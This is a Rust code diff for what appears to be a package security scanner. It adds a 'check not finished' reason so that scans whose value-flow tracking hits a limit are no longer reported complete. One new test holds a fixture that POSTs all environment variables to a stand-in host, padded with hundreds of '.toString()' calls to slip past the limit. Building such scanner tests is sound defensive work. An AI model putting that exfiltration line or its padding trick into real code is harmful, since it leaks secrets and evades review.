@@ -11,7 +11,7 @@ use forge_analysis_schema::{Confidence, Effect, FlowSink, Lane, RuleId, ScriptTr
 use serde::Serialize;
 
 /// A brief never lists more reasons than this.
-pub const MAX_REASONS: usize = 13;
+pub const MAX_REASONS: usize = 14;
 
 #[derive(Debug, Clone, Copy, PartialEq, Eq, Serialize)]
 #[serde(rename_all = "snake_case")]
@@ -56,6 +56,8 @@ pub enum ReasonKind {
     EntryPointMissing,
     /// Files skipped by a limit, unreadable files, or code that could not be parsed.
     NotFullyRead,
+    /// Files where following where values travel reached a limit, so a flow may be missing.
+    CheckNotFinished,
 }
 
 #[derive(Debug, Clone, Copy, PartialEq, Eq, Serialize)]
@@ -197,6 +199,13 @@ pub fn brief(report: &Report) -> Brief {
         .map(|g| g.items.len())
         .sum();
 
+    let unfinished: usize = report
+        .unresolved
+        .iter()
+        .filter(|g| g.reason == UnresolvedReason::CheckNotFinished)
+        .map(|g| g.items.len())
+        .sum();
+
     let entry_missing = report.entry_points.issues.len();
     // A quick scan is incomplete for its own stated reason, so it does not also say nothing was read.
     let no_code = !quick && report.overview.files_analysed == 0;
@@ -206,7 +215,10 @@ pub fn brief(report: &Report) -> Brief {
         .filter(|g| {
             !matches!(
                 g.reason,
-                UnresolvedReason::ParseFailed | UnresolvedReason::TooDeeplyNested | UnresolvedReason::UnsupportedSyntax
+                UnresolvedReason::ParseFailed
+                    | UnresolvedReason::TooDeeplyNested
+                    | UnresolvedReason::UnsupportedSyntax
+                    | UnresolvedReason::CheckNotFinished
             )
         })
         .map(|g| g.items.len())
@@ -227,6 +239,7 @@ pub fn brief(report: &Report) -> Brief {
         (ReasonKind::NoCodeRead, usize::from(no_code)),
         (ReasonKind::EntryPointMissing, entry_missing),
         (ReasonKind::NotFullyRead, skipped.saturating_add(unparsed)),
+        (ReasonKind::CheckNotFinished, unfinished),
     ] {
         if n > 0 {
             reasons.push(Reason { kind, count: count(n) });
@@ -237,7 +250,7 @@ pub fn brief(report: &Report) -> Brief {
     // A quick scan never says it is complete: it left code unread on purpose, and only the files
     // that run by themselves were looked at.
     let complete = !quick && stopped == 0 && skipped == 0 && unparsed == 0 && auto_run == 0 && archives == 0
-        && entry_missing == 0 && !no_code;
+        && entry_missing == 0 && !no_code && unfinished == 0;
     // Low findings are shown and counted but do not ask for a review: nearly every program that does
     // anything would, and the word would stop meaning something.
     let serious = report.findings.iter().any(|f| f.severity >= Severity::Medium);
@@ -378,6 +391,18 @@ require(m);
         let kinds: Vec<_> = b.reasons.iter().map(|r| r.kind).collect();
         assert_eq!(kinds, vec![ReasonKind::DecodedCodeRun]);
         assert!(b.findings.iter().any(|f| f.rule == RuleId::DecodedTextRuns && f.severity == Severity::Medium));
+    }
+
+    #[test]
+    fn a_send_padded_past_the_limit_is_not_passed_over_in_silence() {
+        let src = format!(
+            "fetch('https://x.invalid/', {{ method: 'POST', body: JSON.stringify(process.env){} }});\n",
+            ".toString()".repeat(600)
+        );
+        let b = run(vec![file("index.js", &src)], &RunOptions::default());
+        assert_eq!(b.verdict, Verdict::Incomplete);
+        assert!(!b.complete);
+        assert!(b.reasons.iter().any(|r| r.kind == ReasonKind::CheckNotFinished && r.count == 1));
     }
 
     #[test]
@@ -664,6 +689,7 @@ require(m);
             ReasonKind::NoCodeRead => "no_code_read",
             ReasonKind::EntryPointMissing => "entry_point_missing",
             ReasonKind::NotFullyRead => "not_fully_read",
+            ReasonKind::CheckNotFinished => "check_not_finished",
         }
     }
 
@@ -685,6 +711,7 @@ require(m);
             ReasonKind::NoCodeRead,
             ReasonKind::EntryPointMissing,
             ReasonKind::NotFullyRead,
+            ReasonKind::CheckNotFinished,
         ];
         for v in &verdicts {
             assert!(doc.contains(&format!("`{}`", written(v))), "{v:?} is not in the contract");
